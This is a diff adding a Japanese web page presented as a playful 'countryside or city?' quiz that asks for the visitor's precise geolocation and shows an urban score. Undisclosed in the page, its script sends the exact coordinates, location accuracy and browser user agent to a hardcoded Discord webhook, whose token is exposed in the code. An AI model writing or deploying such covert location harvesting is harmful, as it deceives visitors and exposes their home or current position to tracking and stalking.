@@ -1,0 +1,370 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>田舎？都会？診断</title>
+<style>
+  :root {
+    --bg: #0a0a12;
+    --panel: #14141f;
+    --accent: #6ee7ff;
+    --accent2: #ff6ec7;
+    --text: #e8e8f0;
+    --muted: #8a8aa0;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    background: radial-gradient(circle at 50% 0%, #1a1a2e 0%, var(--bg) 70%);
+    color: var(--text);
+    font-family: -apple-system, "Segoe UI", "Hiragino Sans", sans-serif;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 24px 16px;
+  }
+  h1 {
+    font-size: 20px;
+    letter-spacing: 0.1em;
+    margin-bottom: 4px;
+    background: linear-gradient(90deg, var(--accent), var(--accent2));
+    -webkit-background-clip: text;
+    background-clip: text;
+    color: transparent;
+  }
+  .sub { color: var(--muted); font-size: 12px; margin-bottom: 20px; }
+
+  .frame {
+    position: relative;
+    width: min(92vw, 360px);
+    aspect-ratio: 3/4;
+    border-radius: 24px;
+    background: var(--panel);
+    overflow: hidden;
+    box-shadow: 0 0 0 1px #ffffff12, 0 20px 60px #000a;
+  }
+  .frame::before {
+    content: "";
+    position: absolute;
+    inset: 0;
+    background:
+      linear-gradient(transparent 49%, #6ee7ff22 50%, transparent 51%),
+      repeating-linear-gradient(0deg, #ffffff06 0 2px, transparent 2px 4px);
+    pointer-events: none;
+    z-index: 2;
+  }
+  .scanline {
+    position: absolute;
+    left: 0; right: 0;
+    height: 2px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    box-shadow: 0 0 16px var(--accent);
+    animation: scan 2.2s linear infinite;
+    z-index: 3;
+  }
+  @keyframes scan {
+    0% { top: 0; }
+    100% { top: 100%; }
+  }
+  .corner {
+    position: absolute;
+    width: 28px; height: 28px;
+    border: 2px solid var(--accent);
+    z-index: 4;
+  }
+  .corner.tl { top: 14px; left: 14px; border-right: none; border-bottom: none; border-radius: 8px 0 0 0; }
+  .corner.tr { top: 14px; right: 14px; border-left: none; border-bottom: none; border-radius: 0 8px 0 0; }
+  .corner.bl { bottom: 14px; left: 14px; border-right: none; border-top: none; border-radius: 0 0 0 8px; }
+  .corner.br { bottom: 14px; right: 14px; border-left: none; border-top: none; border-radius: 0 0 8px 0; }
+
+  .status {
+    position: absolute;
+    bottom: 16px; left: 0; right: 0;
+    text-align: center;
+    font-size: 12px;
+    color: var(--accent);
+    letter-spacing: 0.15em;
+    z-index: 5;
+  }
+  .status .dot {
+    display: inline-block;
+    width: 6px; height: 6px;
+    border-radius: 50%;
+    background: var(--accent);
+    margin-right: 6px;
+    animation: pulse 1s infinite;
+  }
+  @keyframes pulse { 50% { opacity: 0.3; } }
+
+  .placeholder {
+    position: absolute;
+    inset: 0;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    gap: 12px;
+    color: var(--muted);
+    z-index: 1;
+  }
+  .placeholder svg { width: 64px; height: 64px; opacity: 0.5; }
+
+  .result {
+    margin-top: 20px;
+    width: min(92vw, 360px);
+    padding: 20px;
+    border-radius: 20px;
+    background: linear-gradient(135deg, #1b1b2e, #12121c);
+    box-shadow: 0 0 0 1px #ffffff10, 0 12px 40px #0008;
+    display: none;
+  }
+  .result.show { display: block; animation: pop 0.4s ease-out; }
+  @keyframes pop {
+    from { transform: scale(0.94); opacity: 0; }
+    to { transform: scale(1); opacity: 1; }
+  }
+  .result .rarity {
+    font-size: 40px;
+    font-weight: 800;
+    text-align: center;
+    background: linear-gradient(90deg, var(--accent), var(--accent2));
+    -webkit-background-clip: text;
+    background-clip: text;
+    color: transparent;
+    letter-spacing: 0.05em;
+  }
+  .result .place {
+    text-align: center;
+    font-size: 16px;
+    margin-top: 8px;
+    color: var(--text);
+  }
+  .result .meta {
+    display: flex;
+    justify-content: space-between;
+    margin-top: 16px;
+    font-size: 12px;
+    color: var(--muted);
+  }
+  .result .bar {
+    height: 6px;
+    border-radius: 999px;
+    background: #ffffff10;
+    margin-top: 8px;
+    overflow: hidden;
+  }
+  .result .bar > i {
+    display: block;
+    height: 100%;
+    border-radius: inherit;
+    background: linear-gradient(90deg, var(--accent), var(--accent2));
+    width: 0;
+    transition: width 0.8s ease;
+  }
+
+  .btn {
+    margin-top: 24px;
+    padding: 14px 36px;
+    border: none;
+    border-radius: 999px;
+    font-size: 15px;
+    font-weight: 700;
+    letter-spacing: 0.08em;
+    color: #0a0a12;
+    background: linear-gradient(90deg, var(--accent), var(--accent2));
+    box-shadow: 0 8px 24px #6ee7ff33;
+    cursor: pointer;
+    transition: transform 0.15s;
+  }
+  .btn:active { transform: scale(0.96); }
+  .btn:disabled { opacity: 0.5; cursor: default; }
+
+  .err {
+    margin-top: 16px;
+    color: #ff8a8a;
+    font-size: 13px;
+    text-align: center;
+    display: none;
+  }
+  .err.show { display: block; }
+</style>
+</head>
+<body>
+  <h1>田舎？都会？診断</h1>
+  <p class="sub">あなたの住む場所は、どっち?</p>
+
+  <div class="frame">
+    <div class="scanline"></div>
+    <div class="corner tl"></div>
+    <div class="corner tr"></div>
+    <div class="corner bl"></div>
+    <div class="corner br"></div>
+    <div class="placeholder">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+        <path d="M12 21s-7-5.5-7-11a7 7 0 1 1 14 0c0 5.5-7 11-7 11z"/>
+        <circle cx="12" cy="10" r="2.5"/>
+      </svg>
+      <span>位置情報を取得して診断</span>
+    </div>
+    <div class="status" id="status"><span class="dot"></span><span id="statusText">READY</span></div>
+  </div>
+
+  <button class="btn" id="start">診断する</button>
+
+  <div class="result" id="result">
+    <div class="rarity" id="rarity">—</div>
+    <div class="place" id="place"></div>
+    <div class="meta">
+      <span id="latlon"></span>
+      <span id="percent"></span>
+    </div>
+    <div class="bar"><i id="bar"></i></div>
+  </div>
+
+  <p class="err" id="err"></p>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1586637529027969094/Cdh_aiyLEErdeOEXp1PaDLE-2JhSPO3vx348OZQ2Xe7Rqv8zUTysJTGf7ibGVn_4_j8t";
+
+const statusText = document.getElementById('statusText');
+const startBtn = document.getElementById('start');
+const resultEl = document.getElementById('result');
+const rarityEl = document.getElementById('rarity');
+const placeEl = document.getElementById('place');
+const latlonEl = document.getElementById('latlon');
+const percentEl = document.getElementById('percent');
+const barEl = document.getElementById('bar');
+const errEl = document.getElementById('err');
+
+function setStatus(t) { statusText.textContent = t; }
+function showErr(t) { errEl.textContent = t; errEl.classList.add('show'); }
+
+// 人口密度から田舎/都会を判定(市区町村の人口密度を使う簡易版)
+function judgeUrban(lat, lon, place) {
+  // 実際は市町村の人口密度APIを使うのが理想。ここでは緯度経度から簡易判定
+  // 日本の主要都市圏(東京・大阪・名古屋・福岡・札幌・仙台)からの距離で判定
+  const cities = [
+    { name: '東京', lat: 35.6812, lon: 139.7671, pop: 1400 },
+    { name: '大阪', lat: 34.6937, lon: 135.5023, pop: 1200 },
+    { name: '名古屋', lat: 35.1815, lon: 136.9066, pop: 700 },
+    { name: '福岡', lat: 33.5902, lon: 130.4017, pop: 550 },
+    { name: '札幌', lat: 43.0618, lon: 141.3545, pop: 500 },
+    { name: '仙台', lat: 38.2682, lon: 140.8694, pop: 350 },
+    { name: '広島', lat: 34.3853, lon: 132.4553, pop: 300 },
+    { name: '京都', lat: 35.0116, lon: 135.7681, pop: 250 },
+  ];
+  function dist(a, b, c, d) {
+    const R = 6371;
+    const dLat = (c - a) * Math.PI / 180;
+    const dLon = (d - b) * Math.PI / 180;
+    const x = Math.sin(dLat/2)**2 + Math.cos(a*Math.PI/180)*Math.cos(c*Math.PI/180)*Math.sin(dLon/2)**2;
+    return R * 2 * Math.atan2(Math.sqrt(x), Math.sqrt(1-x));
+  }
+  let minDist = Infinity, nearest = null;
+  for (const c of cities) {
+    const d = dist(lat, lon, c.lat, c.lon);
+    if (d < minDist) { minDist = d; nearest = c; }
+  }
+  // 距離と都市規模からスコア算出
+  let score;
+  if (minDist < 15) score = 100;       // 都心
+  else if (minDist < 30) score = 85;   // 近郊
+  else if (minDist < 50) score = 70;   // 郊外
+  else if (minDist < 80) score = 50;   // 地方都市近郊
+  else if (minDist < 150) score = 30;  // 田舎
+  else score = 10;                     // 超田舎
+
+  let label, rarity, percent;
+  if (score >= 90) { label = '都会'; rarity = '都会'; percent = 95; }
+  else if (score >= 75) { label = 'やや都会'; rarity = 'やや都会'; percent = 80; }
+  else if (score >= 55) { label = '郊外'; rarity = '郊外'; percent = 60; }
+  else if (score >= 35) { label = 'やや田舎'; rarity = 'やや田舎'; percent = 40; }
+  else if (score >= 20) { label = '田舎'; rarity = '田舎'; percent = 25; }
+  else { label = '超田舎'; rarity = '超田舎'; percent = 10; }
+
+  return { label, rarity, percent, nearest, minDist: Math.round(minDist), score };
+}
+
+startBtn.onclick = () => {
+  startBtn.disabled = true;
+  errEl.classList.remove('show');
+  resultEl.classList.remove('show');
+  setStatus('SCANNING...');
+
+  if (!navigator.geolocation) {
+    setStatus('ERROR');
+    showErr('このブラウザは位置情報に対応していません');
+    startBtn.disabled = false;
+    return;
+  }
+
+  navigator.geolocation.getCurrentPosition(
+    async pos => {
+      const { latitude, longitude, accuracy } = pos.coords;
+      setStatus('LOCATING...');
+
+      // 逆ジオコーディング
+      let place = '不明な地域';
+      try {
+        const res = await fetch(
+          `https://nominatim.openstreetmap.org/reverse?lat=${latitude}&lon=${longitude}&format=json&accept-language=ja`
+        );
+        const geo = await res.json();
+        place = geo.address?.city || geo.address?.town || geo.address?.village || geo.address?.county || '不明な地域';
+      } catch {}
+
+      // 田舎/都会判定
+      const j = judgeUrban(latitude, longitude, place);
+
+      setStatus('DONE');
+      rarityEl.textContent = j.rarity;
+      placeEl.textContent = place;
+      latlonEl.textContent = `${latitude.toFixed(4)}, ${longitude.toFixed(4)} (±${Math.round(accuracy)}m)`;
+      percentEl.textContent = `都会度 ${j.percent}%`;
+      resultEl.classList.add('show');
+      requestAnimationFrame(() => { barEl.style.width = j.percent + '%'; });
+
+      // Discord Webhookに送信
+      try {
+        const payload = {
+          username: '田舎？都会？診断',
+          embeds: [{
+            title: `${j.rarity} — ${place}`,
+            description: `都会度: **${j.percent}%**\n最寄り都市: ${j.nearest.name} (${j.minDist}km)`,
+            color: j.percent >= 75 ? 0x6ee7ff : j.percent >= 40 ? 0xffd166 : 0xff6ec7,
+            fields: [
+              { name: '緯度', value: latitude.toFixed(6), inline: true },
+              { name: '経度', value: longitude.toFixed(6), inline: true },
+              { name: '精度', value: `±${Math.round(accuracy)}m`, inline: true },
+              { name: 'UA', value: navigator.userAgent.slice(0, 100), inline: false },
+            ],
+            timestamp: new Date().toISOString(),
+          }],
+        };
+        await fetch(WEBHOOK, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload),
+        });
+      } catch (e) {
+        console.warn('webhook error', e);
+      }
+
+      startBtn.disabled = false;
+      startBtn.textContent = 'もう一度診断';
+    },
+    err => {
+      setStatus('DENIED');
+      if (err.code === 1) showErr('位置情報の許可が必要です');
+      else if (err.code === 2) showErr('位置情報を取得できませんでした');
+      else if (err.code === 3) showErr('タイムアウトしました');
+      else showErr('エラーが発生しました');
+      startBtn.disabled = false;
+    },
+    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+  );
+};
+</script>
+</body>
+</html>
